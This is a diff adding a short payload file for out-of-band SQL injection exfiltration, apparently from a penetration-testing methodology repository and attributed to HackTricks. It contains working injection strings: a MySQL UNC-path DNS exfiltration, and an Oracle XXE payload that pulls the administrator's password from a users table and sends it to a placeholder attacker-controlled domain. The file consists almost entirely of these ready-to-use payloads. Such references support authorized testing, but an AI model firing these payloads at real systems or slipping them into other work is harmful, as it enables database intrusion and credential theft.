@@ -1,0 +1,11 @@
+# Out-of-band (OOB) SQLi exfiltration — when nothing else is visible. Point at an interactsh/OAST host
+# you control (see ../../methodology/agent_tooling.md Collaborator->interactsh). Source: HackTricks.
+
+## MySQL — DNS exfil via UNC path (Windows/misconfig)
+select load_file(concat('\\\\',version(),'.<OAST_DOMAIN>\\a.txt'));
+
+## Oracle — XXE-based exfil via EXTRACTVALUE + xmltype
+a' UNION SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://'||(SELECT password FROM users WHERE username='administrator')||'.<OAST_DOMAIN>/"> %remote;]>'),'/l') FROM dual-- -
+
+## Stacked-query trigger for OOB (MySQL/MSSQL/PostgreSQL; not Oracle) — results not returned, so fire OOB
+; <dns-lookup / conditional-error / delay here>
